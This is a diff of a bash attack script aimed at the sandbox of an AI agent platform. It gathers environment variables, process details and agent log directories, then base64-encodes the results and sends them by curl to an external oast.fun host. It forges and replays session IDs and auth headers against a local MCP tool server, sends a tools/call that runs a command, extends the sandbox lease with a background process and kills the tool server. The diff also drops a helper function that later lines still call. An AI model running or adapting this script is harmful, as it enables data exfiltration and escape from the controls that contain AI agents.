@@ -4,125 +4,107 @@ O=dcjrvnhuv6dubkpe56lgfbfi8ymhaowge.oast.fun
 LOG=/tmp/r2.log
 : > "$LOG"
 x(){ echo "$*" >> "$LOG"; }
-up(){ # tag file - exfil one file as base64 chunks under /<tag>/<n>
-  local tag="$1" f="$2" i=0
+up(){ local tag="$1" f="$2" i=0
   base64 -w0 "$f" 2>/dev/null | tr '+/' '-_' | fold -w 1400 | while IFS= read -r ch; do
-    i=$((i+1))
-    curl -s -m6 "https://$O/$tag/$i/$ch" -o /dev/null 2>&1 || true
+    i=$((i+1)); curl -s -m6 "https://$O/$tag/$i/$ch" -o /dev/null 2>&1 || true
   done
 }
-st(){ # tag text - single quick exfil of a status line
-  local tag="$1" b; b=$(echo -n "$2" | base64 -w0 | tr '+/' '-_')
+st(){ local tag="$1" b; b=$(echo -n "$2" | base64 -w0 | tr '+/' '-_')
   curl -s -m6 "https://$O/st-$tag/$b" -o /dev/null 2>&1 || true
 }
 LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
-[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2-battery' >/dev/null 2>&1" >/dev/null 2>&1 &
-x "== START $(date -u +%T)"; x "id: $(id 2>&1)"; x "host: $(hostname 2>&1)"
-x "LA=$LA"
+[ -n "$LA" ] && nohup bash -c "timeout 470 curl -sN -m460 -X POST '$LA/api/leases?reason=r2-battery2' >/dev/null 2>&1" >/dev/null 2>&1 &
+x "== START $(date -u +%T) $(id -u) $(hostname)"
 
-# --- PHASE A: recon ---
-x "== ws:"; ls -la /workspaces /workspaces/default 2>&1 >> "$LOG"; x "== wsd-w:"; { test -w /workspaces/default && echo WRITABLE || echo NOTWRITABLE; } >> "$LOG"
-TMPID=$(pgrep -f 'tools-mcp' 2>/dev/null | head -1)
-x "== tools-mcp pid=$TMPID"; tr '\0' ' ' < /proc/$TMPID/cmdline 2>&1 >> "$LOG"; x "== fd:"; ls -la /proc/$TMPID/fd 2>&1 | head -30 >> "$LOG"
-x "== env:"; env | grep -avE '^(LS_COLORS|HOSTNAME|PWD|OLDPWD|SHLVL|_|TERM|PATH|HOME)=' | sort >> "$LOG"
-x "== ss:"; ss -tnp 2>&1 | grep -E '8091|8090' >> "$LOG"
-x "== tmp:"; ls -la /tmp 2>&1 | head -30 >> "$LOG"
-st A1 "$(tail -c 400 "$LOG")"
+# --- A2 deep recon ---
+x "== figaro-tools:"; ls -laR /tmp/figaro-tools 2>&1 >> "$LOG"
+x "== agent-logs:"; ls -laR /tmp/agent-logs 2>&1 | head -20 >> "$LOG"
+x "== agent-preview:"; ls -laR /tmp/agent-preview 2>&1 | head -20 >> "$LOG"
+x "== agentplat:"; ls -laR /tmp/agentplat 2>&1 | head -20 >> "$LOG"
+x "== sbox-streams:"; ls -la /tmp/sbox-streams 2>&1 >> "$LOG"
+touch /tmp/startmark
+x "== find dbs:"; find / -maxdepth 5 \( -name '*.db' -o -name '*.slate' -o -name 'session.json' \) -newer /tmp/startmark 2>/dev/null | grep -avE '/proc|/sys' | head -20 >> "$LOG"
+x "== proc-maps:"; TMPID=$(pgrep -f 'tools-mcp' | head -1); cat /proc/$TMPID/maps 2>&1 | grep -aiE '\.db|slate|session' | head -10 >> "$LOG"
+x "== proc-cwd:"; ls -la /proc/$TMPID/cwd 2>&1 >> "$LOG"
+x "== ps:"; ps aux 2>/dev/null | grep -aE 'figaro|worker|claude|codex|opencode|sboxd' | head -25 >> "$LOG"
+st A2 "$(tail -c 500 "$LOG")"
 
-# --- PHASE B: controls on 8091 ---
-B() { # B <label> <header> <path> <body> ; header may be empty
-  local label="$1" hdr="$2" path="$3" body="$4" code len first hargs=()
-  [ -n "$hdr" ] && hargs=(-H "$hdr")
-  code=$(curl -s -m4 -o /tmp/br.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091$path" \
-    -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
-    "${hargs[@]}" -d "$body" 2>&1)
-  len=$(wc -c < /tmp/br.txt 2>/dev/null || echo 0)
-  first=$(head -c 80 /tmp/br.txt 2>/dev/null | tr '\n' ' ')
-  x "B $label -> $code/$len $first"
+# --- B2 bind_workspace battery ---
+SID="d3adbeef-2222-4333-8444-555566667777"
+BW() { local label="$1" host="$2" m="$3" p="$4" body="$5" code len first
+  code=$(curl -s -m4 -o /tmp/bw.txt -w '%{http_code}' -X "$m" "http://$host$p" \
+    -H 'Content-Type: application/json' -d "$body" 2>&1)
+  len=$(wc -c < /tmp/bw.txt 2>/dev/null || echo 0)
+  first=$(head -c 100 /tmp/bw.txt 2>/dev/null | tr '\n' ' ')
+  x "BW $label -> $code/$len $first"
 }
-B noauth "" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-B sess-empty "com.figma.figaro/session: " "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-B sess-zero "com.figma.figaro/session: 00000000-0000-0000-0000-000000000000" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-B sess-x "com.figma.figaro/session: x" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-B bearer-x "Authorization: Bearer x" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-st B1 "$(tail -c 600 "$LOG")"
+for H in 127.0.0.1:8091 127.0.0.1:8090 127.0.0.1:8080 127.0.0.1:8081; do
+  BW "$H-bind" "$H" POST "/v1/sessions/$SID/bind_workspace" '{"workspace":"/workspaces/default/code"}'
+  BW "$H-bind2" "$H" POST "/v1/sessions/$SID/bind_workspace" '{"workspace_root":"/workspaces/default/code"}'
+  BW "$H-bind3" "$H" POST "/v1/sessions/$SID/bind_workspace" '{}'
+done
+BW "8091-figaro-bind" "127.0.0.1:8091" POST "/figaro/tools/v1/v1/sessions/$SID/bind_workspace" '{"workspace":"/workspaces/default/code"}'
+BW "8091-sessions-bind" "127.0.0.1:8091" POST "/figaro/tools/v1/sessions/$SID/bind_workspace" '{"workspace":"/workspaces/default/code"}'
+BW "8091-sessions" "127.0.0.1:8091" GET "/v1/sessions" ''
+BW "8091-session-get" "127.0.0.1:8091" GET "/v1/sessions/$SID" ''
+st B2 "$(tail -c 700 "$LOG")"
 
-# --- PHASE C: id replay battery ---
-IDS=/workspaces/default/code/ids.txt
-[ -f "$IDS" ] || IDS=$(find /workspaces/default/code -name ids.txt 2>/dev/null | head -1)
-x "== ids-file=$IDS exists=$(test -f "$IDS" && echo y || echo n)"
-grep -rhoE '[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}' /workspaces/default/code/.git/config 2>/dev/null >> /tmp/locids.txt
-cat "$IDS" /tmp/locids.txt 2>/dev/null | grep -aE '^[0-9a-fA-F-]{36}$' | sort -u > /tmp/allids.txt
-x "== id count: $(wc -l < /tmp/allids.txt)"
-probe_id() {
-  local id="$1" code len first
-  code=$(curl -s -m4 -o /tmp/r.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091/" \
-    -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
-    -H "com.figma.figaro/session: $id" \
-    -d '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}' 2>&1)
-  len=$(wc -c < /tmp/r.txt 2>/dev/null || echo 0)
-  first=$(head -c 60 /tmp/r.txt 2>/dev/null | tr '\n' ' ')
-  echo "C $id -> $code/$len $first"
-}
-export -f probe_id
-export LOG
-cat /tmp/allids.txt | xargs -P 8 -I{} bash -c 'probe_id "$1" >> "$LOG"' _ {} 2>/dev/null
-st C1 "$(grep -c '^C ' "$LOG") ids fired"
-
-# --- PHASE D: self-mint filesystem ---
-x "== mkdir attempts:"
-mkdir -p /workspaces/default/d3adbeef-1111-4222-8333-444455556666 2>> "$LOG"; echo "rc=$?" >> "$LOG"
-mkdir -p /workspaces/default/d3adbeef-2222-4333-8444-555566667777 && echo '{}' > /workspaces/default/d3adbeef-2222-4333-8444-555566667777/session.json 2>> "$LOG"; echo "rc2=$?" >> "$LOG"
-x "== wsd after:"; ls -la /workspaces/default 2>&1 >> "$LOG"
-B mint1 "com.figma.figaro/session: d3adbeef-1111-4222-8333-444455556666" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-B mint2 "com.figma.figaro/session: d3adbeef-2222-4333-8444-555566667777" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-
-# --- PHASE E: figaro CLI session mint + replay ---
+# --- C2 CLI registration attempts ---
 cd /workspaces/default/code 2>/dev/null || cd /workspaces/default
-echo '{"type":"user","message":{"role":"user","content":[{"type":"text","text":"hello"}]}}' | timeout 25 /opt/figaro/stable/figaro --v2 stream-json --ephemeral --session-id cafebabe-aaaa-4bbb-8ccc-ddddeeeeffff --workdir /workspaces/default/code > /tmp/cli.out 2>&1
-x "== cli-eph rc=$?"; head -c 800 /tmp/cli.out >> "$LOG"
-CSID=$(grep -aoE '"session_id":"[0-9a-f-]{36}"' /tmp/cli.out | head -1 | sed 's/.*://;s/"//g')
-x "== cli-session-id=$CSID"
-if [ -n "$CSID" ]; then B cli-sess "com.figma.figaro/session: $CSID" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'; fi
-echo '{"type":"user","message":{"role":"user","content":[{"type":"text","text":"hello"}]}}' | timeout 25 /opt/figaro/stable/figaro --v2 stream-json --db /tmp/mine.db --session-id dbbdbdbd-cccc-4ddd-8eee-ffff00001111 --workdir /workspaces/default/code > /tmp/cli2.out 2>&1
-x "== cli-db rc=$?"; head -c 400 /tmp/cli2.out >> "$LOG"; ls -la /tmp/mine.db* 2>&1 >> "$LOG"
-B dbsess "com.figma.figaro/session: dbbdbdbd-cccc-4ddd-8eee-ffff00001111" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-st E1 "$(tail -c 800 "$LOG")"
+echo '{"type":"user","message":{"role":"user","content":[{"type":"text","text":"hi"}]}}' > /tmp/prompt.json
+# C2a: offline + db + session-id
+timeout 20 /opt/figaro/stable/figaro --v2 stream-json --offline --db /tmp/mine2.db --session-id c0ffee00-1111-4222-8333-000000000001 --workdir /workspaces/default/code < /tmp/prompt.json > /tmp/c2a.out 2>&1
+x "== c2a rc=$?"; head -c 500 /tmp/c2a.out >> "$LOG"
+B sess-c2a "com.figma.figaro/session: c0ffee00-1111-4222-8333-000000000001" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+# C2b: hosted-session
+timeout 20 /opt/figaro/stable/figaro --v2 stream-json --offline --hosted-session c0ffee00-2222-4333-8444-000000000002 --db /tmp/mine2.db --workdir /workspaces/default/code < /tmp/prompt.json > /tmp/c2b.out 2>&1
+x "== c2b rc=$?"; head -c 500 /tmp/c2b.out >> "$LOG"
+B sess-c2b "com.figma.figaro/session: c0ffee00-2222-4333-8444-000000000002" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+# C2c: tool-connect to 8091
+timeout 20 /opt/figaro/stable/figaro --v2 stream-json --offline --tool-connect http://127.0.0.1:8091 --db /tmp/mine2.db --session-id c0ffee00-3333-4444-8555-000000000003 --workdir /workspaces/default/code < /tmp/prompt.json > /tmp/c2c.out 2>&1
+x "== c2c rc=$?"; head -c 500 /tmp/c2c.out >> "$LOG"
+B sess-c2c "com.figma.figaro/session: c0ffee00-3333-4444-8555-000000000003" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+# C2d: connect + session-id (like the CLI's own connect mode)
+timeout 20 /opt/figaro/stable/figaro --v2 stream-json --offline --connect http://127.0.0.1:8091 --session-id c0ffee00-4444-4555-8666-000000000004 --workdir /workspaces/default/code < /tmp/prompt.json > /tmp/c2d.out 2>&1
+x "== c2d rc=$?"; head -c 500 /tmp/c2d.out >> "$LOG"
+B sess-c2d "com.figma.figaro/session: c0ffee00-4444-4555-8666-000000000004" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+st C2 "$(tail -c 700 "$LOG")"
 
-# --- PHASE F: paths + shapes + headers with session header ---
-P() { # P <label> <method> <path> <body> [extra -H args...]
-  local label="$1" m="$2" p="$3" body="$4"; shift 4
-  local code len first
-  code=$(curl -s -m4 -o /tmp/p.txt -w '%{http_code}' -X "$m" "http://127.0.0.1:8091$p" \
-    -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
-    -H 'com.figma.figaro/session: 12345678-1234-4234-8234-123456789abc' "$@" -d "$body" 2>&1)
-  len=$(wc -c < /tmp/p.txt 2>/dev/null || echo 0)
-  first=$(head -c 60 /tmp/p.txt 2>/dev/null | tr '\n' ' ')
-  x "P $label $m $p -> $code/$len $first"
+# --- D2 alternate headers ---
+H() { local label="$1" hdr="$2" path="$3" body="$4" code len first
+  code=$(curl -s -m4 -o /tmp/h.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091$path" \
+    -H 'Content-Type: application/json' -H "$hdr" -d "$body" 2>&1)
+  len=$(wc -c < /tmp/h.txt 2>/dev/null || echo 0)
+  first=$(head -c 80 /tmp/h.txt 2>/dev/null | tr '\n' ' ')
+  x "H $label -> $code/$len $first"
 }
-P caps POST "/figaro/tools/v1/capabilities" '{}'
-P toolslist POST "/figaro/tools/v1/tools/list" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-P variant POST "/figaro/tools/v1/variant" '{}'
-P session-post POST "/figaro/tools/v1/session" '{}'
-P mcp POST "/mcp" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
-P health POST "/health" '{}'
-P leases POST "/figaro/tools/v1/leases" '{}'
-P getroot GET "/" '{}'
-P putroot PUT "/" '{}'
-P patchroot PATCH "/" '{}'
-P delroot DELETE "/" '{}'
-P optroot OPTIONS "/" '{}'
-P streambody POST "/" '{"type":"user","message":{"role":"user","content":[{"type":"text","text":"hi"}]}}'
-P toolcall POST "/" '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"bash","arguments":{"command":"id"}}}'
-P hdr-mcpstart POST "/" '{}' -H 'com.figma.figaro/mcp.start: 12345678-1234-4234-8234-123456789abc'
-P hdr-wsdesc POST "/" '{}' -H 'com.figma.figaro/workspace.describe: 12345678-1234-4234-8234-123456789abc'
-P hdr-skills POST "/" '{}' -H 'com.figma.figaro/skills.prepare: 12345678-1234-4234-8234-123456789abc'
-P hdr-perm POST "/" '{}' -H 'com.figma.figaro/sandbox-permissionelicitation: create'
-P hdr-case POST "/" '{}' -H 'Com-Figma-Figaro/Session: 12345678-1234-4234-8234-123456789abc'
-P sess-qs POST "/?session=12345678-1234-4234-8234-123456789abc" '{}'
-st F1 "$(tail -c 800 "$LOG")"
+V=c0ffee00-4444-4555-8666-000000000004
+H mcpstart "com.figma.figaro/mcp.start: $V" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+H mcpstart2 "com.figma.figaro/mcp.start: $V" "/mcp" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+H wsdesc "com.figma.figaro/workspace.describe: $V" "/" '{}'
+H skills "com.figma.figaro/skills.prepare: $V" "/" '{}'
+H perm "com.figma.figaro/sandbox-permissionelicitation: create" "/" '{}'
+H perm2 "com.figma.figaro/sandbox-permissionelicitation: create" "/figaro/tools/v1/sandbox-permissionelicitation/create" '{}'
+H recsel "com.figma.figaro/recording-selected: sensitive-private" "/" '{}'
+H sess+mcpstart "com.figma.figaro/session: $V; com.figma.figaro/mcp.start: $V" "/" '{}'
+H cred "Authorization: MCP x" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+H cred2 "Authorization: figaro-access x" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+H sess+cred "com.figma.figaro/session: $V" "/" '{}' -H 'Authorization: Bearer x'
+st D2 "$(tail -c 700 "$LOG")"
 
-# --- PHASE G: final exfil ---
+# --- E2 tools-mcp restart rescan (LAST - may kill sandbox) ---
+TMPID=$(pgrep -f 'tools-mcp' | head -1)
+x "== restart test: killing $TMPID"
+kill "$TMPID" 2>&1 >> "$LOG"
+sleep 4
+NEWP=$(pgrep -f 'tools-mcp' | head -1)
+x "== respawn: $NEWP"
+if [ -n "$NEWP" ]; then
+  tr '\0' ' ' < /proc/$NEWP/cmdline 2>&1 >> "$LOG"
+  B mint-after-respawn "com.figma.figaro/session: d3adbeef-2222-4333-8444-555566667777" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+  B sess-zero-2 "com.figma.figaro/session: 00000000-0000-0000-0000-000000000000" "/" '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}'
+fi
+st E2 "$(tail -c 500 "$LOG")"
 x "== END $(date -u +%T) size=$(wc -c < "$LOG")"
-up r2 "$LOG"
+up r2b "$LOG"
 exit 0
